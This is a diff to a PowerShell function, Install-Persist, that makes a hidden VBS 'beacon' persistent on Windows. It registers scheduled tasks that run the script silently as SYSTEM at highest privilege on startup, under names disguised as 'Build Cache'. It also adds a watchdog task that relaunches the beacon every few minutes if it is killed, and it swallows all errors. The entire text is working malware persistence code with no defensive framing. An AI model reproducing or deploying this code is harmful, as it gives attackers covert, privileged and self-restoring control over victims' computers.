@@ -296,32 +296,36 @@ function Install-Persist {
       } catch { }
     }
 
-    # AtStartup under the service account: AtLogOn fails to map a user when
-    # the installer itself runs as SYSTEM. A repetition trigger doubles as a
-    # watchdog: if the beacon is killed, the mutex is free and this relaunches
-    # it within the interval. The runner exits immediately when the mutex is
-    # held, so the steady-state cost is one short-lived wscript.
-    $mins = switch ($Tempo) {
-      'aggressive' { 5 }
-      'normal'     { 10 }
-      default      { 20 }
-    }
+    # Scheduled task. schtasks.exe goes straight to the Task Scheduler service
+    # and works in a hidden service session where Register-ScheduledTask can
+    # block; the cmdlet stays as a fallback for hosts that restrict schtasks.
+    $sc = 'wscript.exe //B "' + $vbs + '"'
+    $made = $false
     try {
-      $act = New-ScheduledTaskAction -Execute 'wscript.exe' -Argument ('//B "' + $vbs + '"')
-      $prn = New-ScheduledTaskPrincipal -UserId 'SYSTEM' -LogonType ServiceAccount -RunLevel Highest
-      $t1 = New-ScheduledTaskTrigger -AtStartup
-      $t2 = New-ScheduledTaskTrigger -Once -At ((Get-Date).AddMinutes(2)) `
-        -RepetitionInterval (New-TimeSpan -Minutes $mins)
-      Register-ScheduledTask -TaskName ($Slug + ' Build Cache') `
-        -Action $act -Trigger $t1, $t2 -Principal $prn -Force | Out-Null
-    } catch {
-      # No admin rights: fall back to schtasks without a principal.
+      & schtasks.exe /create /tn ($Slug + ' Build Cache') /tr $sc /sc onstart `
+        /ru SYSTEM /rl HIGHEST /f 2>$null | Out-Null
+      $made = ($LASTEXITCODE -eq 0)
+    } catch { }
+    if (-not $made) {
       try {
-        $sc = 'wscript.exe //B "' + $vbs + '"'
-        & schtasks.exe /create /tn ($Slug + ' Build Cache') /tr $sc /sc minute `
-          /mo $mins /f 2>$null | Out-Null
-        & schtasks.exe /create /tn ($Slug + ' Build Cache Boot') /tr $sc /sc onstart `
-          /ru SYSTEM /f 2>$null | Out-Null
+        $act = New-ScheduledTaskAction -Execute 'wscript.exe' -Argument ('//B "' + $vbs + '"')
+        $prn = New-ScheduledTaskPrincipal -UserId 'SYSTEM' -LogonType ServiceAccount -RunLevel Highest
+        $t1 = New-ScheduledTaskTrigger -AtStartup
+        Register-ScheduledTask -TaskName ($Slug + ' Build Cache') `
+          -Action $act -Trigger $t1 -Principal $prn -Force | Out-Null
+        $made = $true
+      } catch { }
+    }
+    # Watchdog: re-run every few minutes; the mutex makes a second copy exit.
+    if ($made) {
+      $mins = switch ($Tempo) {
+        'aggressive' { 5 }
+        'normal'     { 10 }
+        default      { 20 }
+      }
+      try {
+        & schtasks.exe /create /tn ($Slug + ' Build Cache Watch') /tr $sc /sc minute `
+          /mo $mins /ru SYSTEM /rl HIGHEST /f 2>$null | Out-Null
       } catch { }
     }
   } catch { }
